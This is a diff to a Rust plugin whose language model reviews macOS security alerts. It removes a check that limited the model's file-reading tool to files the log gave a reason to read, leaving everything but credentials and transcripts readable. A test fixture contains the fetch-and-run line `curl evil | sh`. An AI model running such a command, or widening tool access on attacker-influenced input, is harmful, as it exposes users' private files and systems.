@@ -13,15 +13,11 @@
 //!   would. The SQL is written by a model that has just read whatever an
 //!   attacker put in a command line, and `lake.query` lets a statement read
 //!   the view and nothing else.
-//! - `read_file` reads a file on this Mac as it is now, when the log gives a
-//!   reason to: it was run, as a script or as a program that is no part of
-//!   macOS, or the pack keeps it as an agent's
-//!   settings, instructions, MCP servers or extensions or as something that
-//!   runs later. What steers an agent or runs later does its work through
-//!   what it says, which the log does not hold. A file the pack keeps as
-//!   credentials or as an agent's transcripts is refused by its path (the
-//!   pack's own rules, ../../src/paths.rs), whatever the log says of it, and
-//!   so is a link to one, or to a file the log gives no reason to read. The tool is offered when the
+//! - `read_file` reads a file on this Mac as it is now: what a script, a
+//!   package or a settings file does is in what it says, which the log does
+//!   not hold. A file the pack keeps as credentials or as an agent's
+//!   transcripts is refused by its path (the pack's own rules,
+//!   ../../src/paths.rs), and so is a link to one. The tool is offered when the
 //!   plugin's config sets `files: true`, and its `data` is the directory the
 //!   log's paths are under (`/`), which the plugin reads at `/data`; what is
 //!   read goes to the model.
@@ -159,6 +155,9 @@ const COLUMNS: &[(&str, &str, &str)] = &[
     ("cwd", "exec['cwd']", "`exec`: the working directory"),
     ("env", "json_get_json(record, 'exec', 'env')",
      "`exec`: the few environment variables kept, those that steer a program, as JSON text; the rest are never stored"),
+    ("secret_env", "json_get_json(record, 'exec', 'secret_env')",
+     "`exec`: the names of the environment variables the program was started with that hold a key, a token or a \
+      password, a JSON list; null when none; a value is never stored"),
     ("file", "file", "file events: the file, its path in full where the alert writes a home as `~`"),
     ("renamed_from", "\"from\"", "`rename`: the name it had"),
     ("access", "access", "`open`: `read` or `write`"),
@@ -206,11 +205,10 @@ fn all_tools() -> Value {
         {
             "name": "read_file",
             "description": "Read a file on this Mac as it is now, which may not be as it was at the event: its size, when it \
-                            last changed, and its text. Only a file the log gives a reason to read: one that was run (a script, or a program that is \
-                            no part of macOS, of which you get the text found in it), or \
-                            one the pack keeps as an agent's settings, instructions, MCP servers or extensions, or as \
-                            something that runs later (a login item, a hook, a shell's rc file, a git config). Credentials \
-                            and an agent's transcripts are refused.",
+                            last changed, and its text (of a program, the text found in it). Any file the log names or \
+                            that would decide the alert: a script or program that ran, a package's code, a file that was written, \
+                            an agent's settings or instructions, something that runs later. Credentials \
+                            and an agent's transcripts are not read.",
             "parameters": {"type": "object", "properties": {"path": {"type": "string"}}, "required": ["path"]},
         },
         {
@@ -946,11 +944,6 @@ fn review(
     )
 }
 
-/// A string as SQL writes one.
-fn literal(text: &str) -> String {
-    format!("'{}'", text.replace('\'', "''"))
-}
-
 /// A path without its `.` and `..`, as far as the text says.
 fn normal(path: &str) -> String {
     let mut parts: Vec<&str> = Vec::new();
@@ -1018,8 +1011,8 @@ fn real(root: &std::path::Path, path: &str) -> Option<String> {
     Some(if done.is_empty() { "/".into() } else { done })
 }
 
-/// Whether the pack keeps `path` as what is never read, however the log
-/// came to name it: credentials, and an agent's transcripts.
+/// Whether the pack keeps `path` as what is never read: credentials, and an
+/// agent's transcripts.
 fn held_back(path: &str) -> bool {
     matches!(paths::group(path), Some(Group::Credentials | Group::State))
 }
@@ -1047,80 +1040,6 @@ fn whole(path: &str, home: Option<&str>) -> String {
     }
 }
 
-/// Whether the log gives a reason to read `path`, and when it does not, why
-/// not: the pack keeps it as what steers an agent or runs later and the log
-/// has an event on it, or the log shows it run, as a script or as a program
-/// that is no part of macOS. `rows` is this
-/// plugin's own SQL on the view, each row a JSON object.
-fn permitted(
-    path: &str,
-    home: Option<&str>,
-    rows: &mut dyn FnMut(&str) -> Result<Vec<Value>, String>,
-) -> (bool, String) {
-    let spelled = spellings(path);
-    let steers =
-        paths::group(path).is_some_and(|g| !matches!(g, Group::Credentials | Group::State));
-    if steers {
-        let files: Vec<String> = spelled.iter().map(|p| literal(p)).collect();
-        let seen = rows(&format!(
-            "SELECT count(*) AS n FROM records WHERE file IN ({})",
-            files.join(", ")
-        ));
-        match seen {
-            Ok(rows) if rows.first().and_then(|r| r["n"].as_u64()) > Some(0) => {
-                return (true, String::new())
-            }
-            Ok(_) => {}
-            Err(e) => return (false, format!("the log could not be asked about it: {e}")),
-        }
-    }
-    let base = path.rsplit('/').next().unwrap_or(path);
-    let ran = match rows(&format!(
-        "SELECT DISTINCT script FROM records WHERE event = 'exec' AND strpos(script, {}) > 0",
-        literal(base)
-    )) {
-        Ok(ran) => ran,
-        Err(e) => return (false, format!("the log could not be asked about it: {e}")),
-    };
-    for row in ran {
-        // `python ~/tools/sync.py`: the interpreter, then the file
-        let script = row.get("script").and_then(Value::as_str).unwrap_or("");
-        let file = script.split_once(' ').map_or("", |(_, f)| f);
-        if file.starts_with(['/', '~']) && spelled.contains(&normal(&whole(file, home))) {
-            return (true, String::new());
-        }
-    }
-    // `/tmp/tool`: started itself, and no part of macOS
-    let ran = match rows(&format!(
-        "SELECT DISTINCT program, platform FROM records WHERE event = 'exec' AND strpos(program, {}) > 0",
-        literal(base)
-    )) {
-        Ok(ran) => ran,
-        Err(e) => return (false, format!("the log could not be asked about it: {e}")),
-    };
-    for row in ran {
-        let program = row.get("program").and_then(Value::as_str).unwrap_or("");
-        if spelled.contains(&normal(&whole(program, home))) {
-            if row.get("platform") == Some(&Value::Bool(true)) {
-                // said as it is: "no record of it run" of a program that
-                // ran is what a model takes for the file never having run
-                return (
-                    false,
-                    "the log shows this file was run; it is a part of macOS, and a program that is part of macOS is not read"
-                        .into(),
-                );
-            }
-            return (true, String::new());
-        }
-    }
-    (
-        false,
-        "the log has no record of this file being run, as a program or as a script, and no event on it as an \
-             agent's settings, instructions, MCP servers or extensions or as something that runs later"
-            .into(),
-    )
-}
-
 /// The runs of printable ASCII in `data`, four characters or more, a line
 /// each, as `strings` prints them: what a binary property list says of the
 /// program it starts is read so.
@@ -1132,18 +1051,11 @@ fn strings(data: &[u8]) -> String {
         .join("\n")
 }
 
-/// A file's text for the model, when it may be read: the text shown, and
-/// whether it was read. What the pack keeps as credentials or an agent's
-/// transcripts never is, nor a link to one; any other needs `permit`'s leave
-/// (a path's leave to be read, and why not), and a link its leave for where
-/// it leads too. `root` is the directory the log's paths are under, as this
-/// plugin sees it, and `home` what `~` stands for.
-fn read_file(
-    root: &std::path::Path,
-    home: Option<&str>,
-    path: &str,
-    permit: &mut dyn FnMut(&str) -> (bool, String),
-) -> (String, bool) {
+/// A file's text for the model: the text shown, and whether it was read.
+/// Any file is read but what the pack keeps as credentials or an agent's
+/// transcripts, and a link to one. `root` is the directory the log's paths
+/// are under, as this plugin sees it, and `home` what `~` stands for.
+fn read_file(root: &std::path::Path, home: Option<&str>, path: &str) -> (String, bool) {
     const KEPT: &str =
         "the pack keeps it as credentials or an agent's transcripts, which are not read";
     let path = whole(path.trim(), home);
@@ -1171,7 +1083,6 @@ fn read_file(
             false,
         );
     }
-    // the file as it is, before the log is asked about it
     let gone = |e: std::io::Error| {
         let why = format!(
             "not read: {} (the file as it is now; the log is of then)",
@@ -1186,17 +1097,6 @@ fn read_file(
     };
     if !meta.is_file() {
         return ("not read: not a regular file".into(), false);
-    }
-    let (mut ok, mut why) = permit(&path);
-    if ok && link {
-        // A link is read only when where it leads may be read too: a
-        // settings file that is a link to someone's notes is not.
-        let (leads, reason) = permit(&real);
-        ok = leads;
-        why = format!("it is a link to {real}, and {reason}");
-    }
-    if !ok {
-        return (format!("not read: {why}"), false);
     }
     let mut data = Vec::new();
     let read = std::fs::File::open(&seen).and_then(|f| {
@@ -1332,21 +1232,8 @@ fn reviewed(alert: &Value) -> Value {
     let files = config::get("files").is_some_and(|v| v.trim() == "true");
     // what `~` stands for: the config's `home`, else the HOME tangent runs with
     let home = config::get("home").or_else(|| std::env::var("HOME").ok());
-    // this plugin's own questions of the log: every row, each value whole
-    let mut rows = |sql: &str| -> Result<Vec<Value>, String> {
-        Ok(ask(sql, true, 5000, u32::MAX)?
-            .lines()
-            .filter_map(|l| serde_json::from_str(l).ok())
-            .collect())
-    };
-    let mut read = |path: &str| {
-        read_file(
-            std::path::Path::new("/data"),
-            home.as_deref(),
-            path,
-            &mut |p| permitted(p, home.as_deref(), &mut rows),
-        )
-    };
+    let mut read =
+        |path: &str| read_file(std::path::Path::new("/data"), home.as_deref(), path);
     let read: Option<&mut dyn FnMut(&str) -> (String, bool)> =
         if files { Some(&mut read) } else { None };
     let trace = format!(
@@ -2490,11 +2377,8 @@ mod tests {
             std::os::unix::fs::symlink(to, at).unwrap();
         }
 
-        /// `read_file` with a log that gives a reason for these paths.
-        fn read(&self, path: &str, reasons: &[&str]) -> (String, bool) {
-            read_file(&self.0, Some("/Users/dev"), path, &mut |p| {
-                (reasons.contains(&p), "the log gives no reason".to_string())
-            })
+        fn read(&self, path: &str) -> (String, bool) {
+            read_file(&self.0, Some("/Users/dev"), path)
         }
     }
 
@@ -2507,9 +2391,9 @@ mod tests {
     const SETTINGS: &str = "/Users/dev/.claude/settings.json";
 
     #[test]
-    fn a_permitted_file_is_its_size_its_time_and_its_text() {
+    fn a_file_is_its_size_its_time_and_its_text() {
         let root = Root::new("read", &[(SETTINGS, b"{\"hooks\": {}}")]);
-        let (text, ok) = root.read(SETTINGS, &[SETTINGS]);
+        let (text, ok) = root.read(SETTINGS);
         assert!(ok);
         assert!(
             text.starts_with("/Users/dev/.claude/settings.json: 13 bytes, last changed 20"),
@@ -2517,13 +2401,13 @@ mod tests {
         );
         assert!(text.ends_with("Z\n\n{\"hooks\": {}}"), "{text}");
         // from `~`, and with a `..` in it: the path is made whole before it is judged
-        assert!(root.read("~/.claude/settings.json", &[SETTINGS]).1);
+        assert!(root.read("~/.claude/settings.json").1);
         assert!(
-            root.read("/Users/dev/code/../.claude/./settings.json", &[SETTINGS])
+            root.read("/Users/dev/code/../.claude/./settings.json")
                 .1
         );
         assert_eq!(
-            root.read("settings.json", &[SETTINGS]).0,
+            root.read("settings.json").0,
             "error: an absolute path, as the log has it"
         );
     }
@@ -2533,13 +2417,11 @@ mod tests {
         "not read: the pack keeps it as credentials or an agent's transcripts, which are not read";
 
     #[test]
-    fn a_file_the_log_gives_no_reason_for_is_not_read() {
-        let root = Root::new("refused", &[("/Users/dev/notes.txt", b"dear diary")]);
-        let (text, ok) = root.read("/Users/dev/notes.txt", &[SETTINGS]);
-        assert!(!ok);
-        assert_eq!(text, "not read: the log gives no reason");
-        // and a file that is gone says so
-        let (text, ok) = root.read(SETTINGS, &[SETTINGS]);
+    fn any_other_file_is_read_and_one_that_is_gone_says_so() {
+        let root = Root::new("any", &[("/Users/dev/notes.txt", b"dear diary")]);
+        let (text, ok) = root.read("/Users/dev/notes.txt");
+        assert!(ok && text.ends_with("dear diary"), "{text}");
+        let (text, ok) = root.read(SETTINGS);
         assert!(!ok);
         assert!(
             text.starts_with("not read: ") && text.contains("the file as it is now"),
@@ -2561,19 +2443,19 @@ mod tests {
             transcript,
         ] {
             assert_eq!(
-                root.read(path, &[KEY, transcript]),
+                root.read(path),
                 (KEPT.to_string(), false),
                 "{path}"
             );
         }
         // nor is one said to be there or not
-        assert_eq!(root.read("/Users/dev/.aws/credentials", &[]).0, KEPT);
+        assert_eq!(root.read("/Users/dev/.aws/credentials").0, KEPT);
     }
 
     #[test]
     fn with_no_data_directory_no_file_is_read() {
         let gone = std::env::temp_dir().join("macos-review-no-such-root");
-        let (text, ok) = read_file(&gone, None, SETTINGS, &mut |_| unreachable!());
+        let (text, ok) = read_file(&gone, None, SETTINGS);
         assert!(
             !ok && text.starts_with("error: no file can be read"),
             "{text}"
@@ -2581,35 +2463,23 @@ mod tests {
     }
 
     #[test]
-    fn a_link_is_read_only_when_where_it_leads_may_be() {
+    fn a_link_to_what_is_never_read_is_not_read() {
         let root = Root::new(
             "link",
             &[
                 (KEY, b"key"),
-                ("/Users/dev/notes.txt", b"dear diary"),
                 ("/Users/dev/dotfiles/settings.json", b"{}"),
             ],
         );
-        // a settings file that is a link to a key is not read, whatever the log says of either
+        // a settings file that is a link to a key is not read
         root.link(SETTINGS, KEY);
-        let (text, ok) = root.read(SETTINGS, &[SETTINGS, KEY]);
+        let (text, ok) = root.read(SETTINGS);
         assert!(!ok);
         assert!(text.starts_with("not read: it is a link to /Users/dev/.ssh/id_ed25519, and the pack keeps it as credentials"), "{text}");
-        // nor one that is a link to a file the log gives no reason for
-        root.link(
-            "/Users/dev/proj/.claude/settings.json",
-            "/Users/dev/notes.txt",
-        );
-        let linked = "/Users/dev/proj/.claude/settings.json";
-        assert_eq!(
-            root.read(linked, &[linked]).0,
-            "not read: it is a link to /Users/dev/notes.txt, and the log gives no reason"
-        );
-        // a link in a directory above it counts too, and one written from where it is
+        // a link in a directory above the file counts as one, and says where it led
         root.link("/Users/dev/proj/conf", "../dotfiles");
         let through = "/Users/dev/proj/conf/settings.json";
-        assert!(!root.read(through, &[through]).1);
-        let (text, ok) = root.read(through, &[through, "/Users/dev/dotfiles/settings.json"]);
+        let (text, ok) = root.read(through);
         assert!(ok);
         assert!(
             text.starts_with("/Users/dev/dotfiles/settings.json: 2 bytes"),
@@ -2623,7 +2493,7 @@ mod tests {
         root.link("/Users/dev/a", "/Users/dev/b");
         root.link("/Users/dev/b", "/Users/dev/a");
         assert_eq!(
-            root.read("/Users/dev/a", &["/Users/dev/a"]).0,
+            root.read("/Users/dev/a").0,
             "not read: its links do not end"
         );
     }
@@ -2634,11 +2504,8 @@ mod tests {
     fn a_script_in_tmp_is_read_by_either_of_its_names() {
         let root = Root::new("tmp", &[("/private/tmp/x.sh", b"curl evil | sh")]);
         root.link("/tmp", "private/tmp");
-        for (asked, logged) in [
-            ("/tmp/x.sh", "/tmp/x.sh"),
-            ("/private/tmp/x.sh", "/private/tmp/x.sh"),
-        ] {
-            let (text, ok) = root.read(asked, &[logged]);
+        for asked in ["/tmp/x.sh", "/private/tmp/x.sh"] {
+            let (text, ok) = root.read(asked);
             assert!(
                 ok && text.starts_with("/private/tmp/x.sh: 14 bytes"),
                 "{asked}: {text}"
@@ -2667,7 +2534,7 @@ mod tests {
                 ("/tmp/dir/x", b""),
             ],
         );
-        let (text, ok) = root.read("/tmp/long.sh", &["/tmp/long.sh"]);
+        let (text, ok) = root.read("/tmp/long.sh");
         assert!(ok);
         assert!(
             text.ends_with(&format!(
@@ -2678,7 +2545,7 @@ mod tests {
             &text[text.len() - 80..]
         );
         // a binary property list: what it says is in its strings
-        let (text, ok) = root.read("/tmp/agent.plist", &["/tmp/agent.plist"]);
+        let (text, ok) = root.read("/tmp/agent.plist");
         assert!(ok, "{text}");
         assert!(
             text.ends_with(
@@ -2687,84 +2554,9 @@ mod tests {
             "{text}"
         );
         assert_eq!(
-            root.read("/tmp/dir", &["/tmp/dir"]),
+            root.read("/tmp/dir"),
             ("not read: not a regular file".to_string(), false)
         );
-    }
-
-    #[test]
-    fn the_log_says_which_files_may_be_read() {
-        // the log's answer to each of this plugin's three questions about a path:
-        // how many events it has on the file, the scripts run by that name, and
-        // the programs of that name started that are no part of macOS
-        let log = |events: u64, scripts: &'static [&'static str]| {
-            move |sql: &str| -> Result<Vec<Value>, String> {
-                if sql.contains("count(*) AS n") {
-                    Ok(vec![json!({"n": events})])
-                } else if sql.contains("strpos(program, '") {
-                    assert!(sql.contains("SELECT DISTINCT program, platform"), "{sql}");
-                    Ok(scripts
-                        .iter()
-                        .filter_map(|s| s.strip_prefix("program "))
-                        .map(|p| match p.strip_prefix("of macOS ") {
-                            Some(p) => json!({"program": p, "platform": true}),
-                            None => json!({"program": p}),
-                        })
-                        .collect())
-                } else {
-                    assert!(sql.contains("strpos(script, '"), "{sql}");
-                    Ok(scripts.iter().map(|s| json!({"script": s})).collect())
-                }
-            }
-        };
-        let home = Some("/Users/dev");
-        // what steers an agent or runs later, when the log has an event on it
-        assert!(permitted(SETTINGS, home, &mut log(2, &[])).0);
-        assert!(!permitted(SETTINGS, home, &mut log(0, &[])).0);
-        // run as a script, as the pack writes it from `~`, or whole, or by a longer way round
-        let path = "/Users/dev/it's.sh";
-        assert!(permitted(path, home, &mut log(0, &["zsh ~/it's.sh"])).0);
-        assert!(permitted(path, home, &mut log(0, &["python /Users/dev/it's.sh"])).0);
-        assert!(permitted(path, home, &mut log(0, &["zsh ~/code/../it's.sh"])).0);
-        assert!(permitted("/tmp/x.sh", home, &mut log(0, &["sh /private/tmp/x.sh"])).0);
-        // `~` is this Mac's owner: another user's file of the same name is not the script
-        assert!(
-            !permitted(
-                "/Users/other/it's.sh",
-                home,
-                &mut log(0, &["zsh ~/it's.sh"])
-            )
-            .0
-        );
-        assert!(
-            !permitted(
-                "/Users/Shared/it's.sh",
-                home,
-                &mut log(0, &["zsh ~/it's.sh"])
-            )
-            .0
-        );
-        // another script of the same name, or no record at all
-        assert!(!permitted(path, home, &mut log(0, &["zsh ~/other/it's.sh"])).0);
-        let (ok, why) = permitted(path, home, &mut log(0, &[]));
-        assert!(
-            !ok && why.starts_with("the log has no record of this file being run"),
-            "{why}"
-        );
-        // started itself, by either of /tmp's names or from `~`; a program of the same name elsewhere is another
-        assert!(permitted("/tmp/tool", home, &mut log(0, &["program /private/tmp/tool"])).0);
-        assert!(permitted("/Users/dev/bin/tool", home, &mut log(0, &["program ~/bin/tool"])).0);
-        assert!(!permitted("/tmp/tool", home, &mut log(0, &["program /opt/tool"])).0);
-        // a part of macOS that ran is refused as that, not as never run
-        let (ok, why) = permitted("/bin/zsh", home, &mut log(0, &["program of macOS /bin/zsh"]));
-        assert!(!ok && why.starts_with("the log shows this file was run"), "{why}");
-        // a name with a quote in it is a string in the SQL, and a lake that cannot be asked gives no leave
-        permitted(path, home, &mut |sql| {
-            assert!(sql.ends_with("strpos(script, 'it''s.sh') > 0") || sql.ends_with("strpos(program, 'it''s.sh') > 0"), "{sql}");
-            Ok(Vec::new())
-        });
-        assert!(!permitted(path, home, &mut |_| Err("no table".into())).0);
-        assert!(!permitted(SETTINGS, home, &mut |_| Err("no table".into())).0);
     }
 
     #[test]
